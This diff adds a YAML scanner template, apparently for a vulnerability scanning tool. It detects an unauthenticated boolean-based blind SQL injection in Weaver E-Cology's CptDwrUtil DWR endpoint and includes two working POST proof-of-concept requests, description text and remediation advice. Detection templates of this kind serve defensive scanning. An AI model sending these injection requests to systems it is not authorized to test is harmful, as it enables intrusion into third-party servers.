@@ -1,0 +1,113 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0499
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /dwr/call/plaincall/CptDwrUtil.ifNewsCheckOutByCurrentUser.dwr
+    Headers: 'Content-Type: text/plain'
+    PostData: |-
+      callCount=1
+      page=
+      httpSessionId=
+      scriptSessionId=
+      c0-scriptName=CptDwrUtil
+      c0-methodName=ifNewsCheckOutByCurrentUser
+      c0-id=0
+      c0-param0=string:1 AND 1=1
+      c0-param1=string:1
+      batchId=0
+    AdditionalParams: ""
+    Remark: 布尔真分支：c0-param0 注入 1 AND 1=1，期望返回 true
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /dwr/call/plaincall/CptDwrUtil.ifNewsCheckOutByCurrentUser.dwr
+    Headers: 'Content-Type: text/plain'
+    PostData: |-
+      callCount=1
+      page=
+      httpSessionId=
+      scriptSessionId=
+      c0-scriptName=CptDwrUtil
+      c0-methodName=ifNewsCheckOutByCurrentUser
+      c0-id=0
+      c0-param0=string:1 AND 1=2
+      c0-param1=string:1
+      batchId=0
+    AdditionalParams: ""
+    Remark: 布尔假分支：c0-param0 注入 1 AND 1=2，期望返回 false
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: "true"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: "false"
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - weaver
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微 E-Cology CptDwrUtil SQL注入（布尔盲注）
+    Description: |-
+      泛微 E-Cology 的 DWR 直调接口 /dwr/call/plaincall/CptDwrUtil.ifNewsCheckOutByCurrentUser.dwr
+      未鉴权，c0-param0 参数直接拼进 SQL：注入 1 AND 1=1 / 1 AND 1=2 时 DWR 分别返回 true/false。
+      （**布尔双分支判定**）：真分支响应含 true 且假分支响应含 false，两者同时成立才判定——
+      单一特征不判命中，误报率低。已知边界：DWR 对注入报错时返回 exception（漏报）；两分支都返回
+      相同字面量的实现不判命中。语料中的 DocDwrUtil 变体已由存量模版覆盖，本模版针对 CptDwrUtil 端点。
+    Solution: 升级泛微 E-Cology 到官方修复版本；DWR 调用白名单化并对参数做类型校验；审计 dwr 接口访问日志。
+    AffectedProducts: 泛微 e-cology（DWR 组件）
+  en:
+    Name: Weaver E-Cology CptDwrUtil SQL Injection (boolean-based blind)
+    Description: |-
+      The DWR direct-call endpoint /dwr/call/plaincall/CptDwrUtil.ifNewsCheckOutByCurrentUser.dwr of
+      Weaver E-Cology is unauthenticated and concatenates c0-param0 into SQL: injecting 1 AND 1=1 / 1 AND 1=2
+      makes DWR return true/false respectively.
+      Judgment basis (**boolean dual-branch judgment**): the true branch response contains true AND the false
+      branch contains false — both must hold, keeping false positives low. Known limitations: DWR returning an
+      exception on injection errors means a miss; implementations returning identical literals do not match. The
+      corpus's DocDwrUtil variant is already covered by an existing template; this one targets the CptDwrUtil
+      endpoint.
+    Solution: Upgrade Weaver E-Cology to the official fixed version; whitelist DWR calls and type-check parameters; audit dwr endpoint access logs.
+    AffectedProducts: Weaver e-cology (DWR component)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
